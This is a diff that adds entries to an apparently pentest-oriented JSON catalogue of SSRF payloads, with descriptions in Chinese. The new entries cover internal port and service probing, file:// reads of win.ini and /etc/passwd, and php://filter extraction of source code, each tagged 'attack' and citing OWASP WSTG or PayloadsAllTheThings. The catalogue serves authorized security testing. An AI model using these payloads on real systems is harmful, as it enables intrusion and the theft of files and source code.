@@ -38,6 +38,17 @@
       "source": "OWASP WSTG"
     },
     {
+      "id": "ssrf-internal-port",
+      "title": "内网端口与服务探测",
+      "category": "本机与内网",
+      "code": "http://{{ip}}:{{port}}/",
+      "desc": "遍历内网主机端口，依据响应时间、报错差异或 Banner 判断服务是否开放；ip、port 填授权范围内的目标。",
+      "tags": ["ssrf", "intranet", "port"],
+      "vars": ["ip", "port"],
+      "risk": "attack",
+      "source": "OWASP WSTG"
+    },
+    {
       "id": "ssrf-aws-metadata",
       "title": "AWS 元数据服务",
       "category": "云元数据",
@@ -102,6 +113,28 @@
       "vars": [],
       "risk": "attack",
       "source": "PayloadsAllTheThings"
+    },
+    {
+      "id": "ssrf-file-windows",
+      "title": "file 协议读 Windows 文件",
+      "category": "协议利用",
+      "code": "file:///C:/Windows/win.ini",
+      "desc": "Windows 目标上验证 file 协议能否读取本地文件，返回内容出现 [fonts] 等段落说明读取成功；Linux 对应 /etc/passwd。",
+      "tags": ["ssrf", "file", "windows"],
+      "vars": [],
+      "risk": "attack",
+      "source": "PayloadsAllTheThings"
+    },
+    {
+      "id": "ssrf-php-filter",
+      "title": "php://filter 读源码",
+      "category": "协议利用",
+      "code": "php://filter/read=convert.base64-encode/resource=index.php",
+      "desc": "后端用 file_get_contents / curl 读取传入地址时，可直接指定 PHP 过滤器把源码 Base64 输出，返回内容解码即可；resource 换成实际文件。",
+      "tags": ["ssrf", "php", "filter", "source"],
+      "vars": [],
+      "risk": "attack",
+      "source": "PHP 官方文档 php://filter"
     },
     {
       "id": "ssrf-gopher-redis",
